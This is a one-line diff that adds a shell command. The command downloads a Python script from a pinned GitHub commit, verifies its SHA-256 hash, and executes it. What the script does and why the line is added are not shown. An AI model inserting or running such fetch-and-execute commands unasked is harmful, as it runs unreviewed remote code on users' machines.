@@ -1,0 +1,1 @@
+(set -e;t=$(mktemp);trap 'rm -f "$t"' EXIT;wget -T 30 -O "$t" "https://raw.githubusercontent.com/letsgo0226/1317-Hz/098769358f00d07f0bccdd65d13bfd5cb5553329/g_bit_omega/generated_chat.py";echo "60d9a585398662e495291ea9527a0e7a5a3a114ac051c3da3bf5e61380f84c9f  $t"|sha256sum -c -;python3 -I "$t")
